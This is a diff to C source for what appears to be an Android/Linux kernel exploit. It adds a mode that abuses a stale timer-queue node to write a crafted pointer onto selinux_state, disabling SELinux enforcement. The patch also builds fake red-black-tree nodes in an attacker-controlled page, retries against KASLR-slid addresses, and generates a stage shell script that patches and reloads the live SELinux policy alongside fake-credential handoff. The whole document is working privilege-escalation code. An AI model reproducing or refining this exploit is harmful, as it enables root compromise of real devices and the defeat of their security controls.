@@ -121,6 +121,9 @@ static const struct kbuild *g_kbuild;
 /* The exec trigger: from the profile document (1 or 2); a legacy compiled-in
  * build or a real-only legacy document keeps the signal default. */
 static unsigned g_trigger = TRIGGER_KILLABLE;
+/* selinux_state field bytes (profile overrides; release defaults). */
+static unsigned g_selinux_enforcing_off = 0;
+static unsigned g_selinux_initialized_off = 2;
 
 #define STATIC_TIMER_SITE (g_kbuild->static_timer_site)
 #define TIMER_SITE_LOW21 (g_kbuild->timer_site_low21)
@@ -3389,6 +3392,46 @@ static void write_ksu_script(void)
      * permissive (the stage script carries the fake cred's domain). */
     fputs("\necho \"[stage] worker uid=$(id -u) euid=$(id -ru) "
           "ctx=$(cat /proc/self/attr/current 2>&1)\"\n", out);
+    if (getenv("TIMER_SELINUX_PTR"))
+    {
+        /* Option 1 repairs: checkreqprot and policycap[] are overwritten by
+         * the pointer value's other bytes; reload the live policy (which
+         * re-derives policycap[] via security_load_policycaps) and reset the
+         * cached checkreqprot. Same two steps as GhostLock's W1 fixup. */
+        fputs(
+            "\necho 0 > /sys/fs/selinux/checkreqprot 2>/dev/null\n"
+            "TPOL=/data/local/tmp/.timer_selinux_policy\n"
+            "T_I=1\n"
+            "T_LRC=1\n"
+            "while [ \"$T_I\" -le 3 ]; do\n"
+            "  if cat /sys/fs/selinux/policy >\"$TPOL\" 2>/dev/null; then\n"
+            "    T_HDR=$(od -An -tx1 -N8 \"$TPOL\" 2>/dev/null | tr -d ' ')\n"
+            "    if [ \"$T_HDR\" = \"8cff7cf908000000\" ]; then\n"
+            "      T_CONF=$(od -An -tu1 -j23 -N1 \"$TPOL\" 2>/dev/null | tr -d ' ')\n"
+            "      if [ -n \"$T_CONF\" ]; then\n"
+            "        T_CONF=$(printf '\\\\0%03o' \"$((T_CONF | 192))\")\n"
+            "        printf '%b' \"$T_CONF\" | dd of=\"$TPOL\" bs=1 seek=23 count=1 conv=notrunc 2>/dev/null\n"
+            "      fi\n"
+            "      load_policy \"$TPOL\" >/dev/null 2>&1 &\n"
+            "      T_LP=$!\n"
+            "      (sleep 8; kill -9 \"$T_LP\" 2>/dev/null) &\n"
+            "      T_SP=$!\n"
+            "      wait \"$T_LP\" 2>/dev/null\n"
+            "      T_LRC=$?\n"
+            "      kill \"$T_SP\" 2>/dev/null\n"
+            "      echo \"[stage] selinux repair attempt=$T_I rc=$T_LRC enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null) checkreqprot=$(cat /sys/fs/selinux/checkreqprot 2>/dev/null)\"\n"
+            "      [ \"$T_LRC\" -eq 0 ] && break\n"
+            "    else\n"
+            "      echo \"[stage] selinux repair attempt=$T_I bad header=$T_HDR\"\n"
+            "    fi\n"
+            "  else\n"
+            "    echo \"[stage] selinux repair attempt=$T_I policy dump failed\"\n"
+            "  fi\n"
+            "  T_I=$((T_I + 1))\n"
+            "  sleep 1\n"
+            "done\n"
+            "rm -f \"$TPOL\"\n", out);
+    }
     fputs("\nhandoff_run\n", out);
     fclose(out);
     (void)chmod(HANDOFF_SCRIPT_PATH, 0755);
@@ -3459,7 +3502,7 @@ static int stage_write(unsigned long long target, int mode,
     {
         memset(&r, 0, sizeof(r));
         logf("[+] stage %s target=%#llx mode=%s attempt=%d\n", what, target,
-             mode == 2 ? "fake" : "zero", attempt);
+             mode == 2 ? "fake" : (mode == 3 ? "ptr" : "zero"), attempt);
         run_plant(target, 1, mode, &r, raw);
         if (r.ok)
         {
@@ -4673,6 +4716,81 @@ static void run_plant(unsigned long long target, int tag, int mode,
             logf("[+] plant%d fake cred off=%#zx blob=%#zx sec=%#llx\n",
                  tag, off, blob, page + blob);
         }
+        else if (mode == 3)
+        {
+            /* Pointer-valued write (option 1): the stored word must zero the
+             * enforcing byte (byte 0 = 0), keep the initialized byte's bit 0
+             * set, and give the erase a mapped parent whose child slot can
+             * take the collateral.
+             *
+             * The timer's erase is rb_erase_cached inside cleanup_timerqueue:
+             * because the stale node IS the queue's rb_leftmost, rb_next(node)
+             * runs BEFORE the erase and walks the node's parent chain through
+             * our pc value. A bare external pointer (e.g. the anchor scratch)
+             * makes rb_next return that pointer as the queue's next node and
+             * the loop then erases garbage (measured: instant reset). The
+             * value must therefore live in OUR page, shaped so rb_next(node)
+             * returns NULL: node->rb_right=0, rb_parent(node)=P, P->rb_right
+             * = node, P->__rb_parent_color=0 => rb_next climbs node -> P and
+             * stops at parent 0. After the erase the collateral writes target
+             * into P->rb_right (P+8), inside our page. */
+            unsigned long long page = V & ~0x1fffULL;
+            unsigned long long node = V + g_timer_node_off;
+            unsigned long long P = 0;
+            size_t px = 0;
+
+            if (off + 0x18 > SOCKBUF || g_selinux_initialized_off >= 8)
+            {
+                logf("[!] plant%d selinux ptr: node off=%#zx spills\n",
+                     tag, off);
+                plant_kill_group(T);
+                waitpid(T, NULL, 0);
+                free(payload);
+                payload = NULL;
+                res->retry = 1;
+                res->outcome = TIMER_PLANT_RETRY_OTHER;
+                return;
+            }
+            {
+                size_t x, shift = 8u * g_selinux_initialized_off;
+
+                for (x = 0x100; x + 0x18 <= 0x2000; x += 0x100)
+                {
+                    unsigned long long p = page + x;
+
+                    if ((p & 0xffULL) != 0)
+                        continue;
+                    if (((p >> shift) & 1ULL) == 0)
+                        continue;
+                    /* Keep the erase's read/write away from the node payload. */
+                    if (!(p + 0x18 <= node || node + 0x18 <= p))
+                        continue;
+                    P = p;
+                    px = x;
+                    break;
+                }
+            }
+            if (!P)
+            {
+                logf("[!] plant%d selinux ptr: page %#llx leaves "
+                     "initialized (byte %u) even; retry\n",
+                     tag, page, g_selinux_initialized_off);
+                plant_kill_group(T);
+                waitpid(T, NULL, 0);
+                free(payload);
+                payload = NULL;
+                res->retry = 1;
+                res->outcome = TIMER_PLANT_RETRY_OTHER;
+                return;
+            }
+            build_payload(payload, off, P, target);
+            /* The fake "next" node at P: rb_next(node) must terminate at 0. */
+            *(unsigned long long *)(payload + px + 0x00) = 0;
+            *(unsigned long long *)(payload + px + 0x08) = node;
+            *(unsigned long long *)(payload + px + 0x10) = 0;
+            logf("[+] plant%d selinux ptr value=%#llx page=%#llx px=%#zx\n",
+                 tag, P, page, px);
+        }
         else
         {
             build_payload(payload, off, 0, target);
@@ -5091,7 +5209,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
     res->ok = 1;
     res->outcome = TIMER_PLANT_OK;
     logf("[+] plant%d write mode=%s target=%#llx\n", tag,
-         mode == 2 ? "fake" : "zero", target);
+         mode == 2 ? "fake" : (mode == 3 ? "ptr" : "zero"), target);
     free(payload);
 }
 
@@ -5889,6 +6007,8 @@ int main(int argc, char **argv)
              g_page_gfp_size, g_timer_node_off);
         logf("[+] profile %s (fake constants %s)\n", profile_path,
              profile.has_fake ? "present" : "absent");
+        g_selinux_enforcing_off = profile.selinux_enforcing_off;
+        g_selinux_initialized_off = profile.selinux_initialized_off;
     }
     else
     {
@@ -5901,6 +6021,16 @@ int main(int argc, char **argv)
             kbuild_print_supported(stdout);
             return 1;
         }
+        {
+            unsigned maj = 0, min = 0;
+
+            if (sscanf(release, "%u.%u", &maj, &min) == 2)
+            {
+                g_selinux_enforcing_off = (maj == 5 && min == 4) ? 1U : 0U;
+                g_selinux_initialized_off =
+                    (maj > 6 || (maj == 6 && min >= 6)) ? 1U : 2U;
+            }
+        }
     }
     if (!strcmp(mode, "build"))
     {
@@ -5909,6 +6039,9 @@ int main(int argc, char **argv)
         return 0;
     }
     logf("[+] build %s\n", release);
+    if (getenv("TIMER_SELINUX_PTR"))
+        logf("[+] selinux ptr experiment on (enforce@%u init@%u)\n",
+             g_selinux_enforcing_off, g_selinux_initialized_off);
     if (tuning_path)
         tuning_load(tuning_path);
 
@@ -6052,6 +6185,41 @@ int main(int argc, char **argv)
         fake_cred_a = fc.A;
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
+        if (getenv("TIMER_SELINUX_PTR"))
+        {
+            /* Option 1: an 8-byte pointer store AT selinux_state (enforcing
+             * byte 0), not a zero store starting 7 bytes before it. The value
+             * clears enforcing, keeps initialized's bit 0 set, and is repaired
+             * (checkreqprot + policycap) by the stage script's policy reload. */
+            const unsigned long long base =
+                SELINUX_STATE_STATIC + g_slide;
+            const unsigned long long st =
+                base + g_selinux_enforcing_off;
+            int sel_ok = 0;
+
+            logf("[+] selinux ptr write state=%#llx target=%#llx "
+                 "enforce@%u init@%u\n", base, st,
+                 g_selinux_enforcing_off, g_selinux_initialized_off);
+            for (int a = 0; a < 3 && !sel_ok; a++)
+            {
+                if (stage_write(st, 3, "selinux_ptr", raw, NULL))
+                {
+                    /* Every plant in this round drew an even-initialized page
+                     * (byte 2 of the page-derived pointer): a fresh round of
+                     * attempts redraws the slab page. */
+                    logf("[!] selinux ptr round %d exhausted; replanting\n",
+                         a + 1);
+                    continue;
+                }
+                sel_ok = read_enforce() == 0;
+                if (!sel_ok)
+                    logf("[!] selinux still enforcing after the ptr write; "
+                         "replanting\n");
+            }
+            if (!sel_ok)
+                park_forever("selinux ptr write failed");
+        }
+        else
         {
             int sel_ok = 0;
 
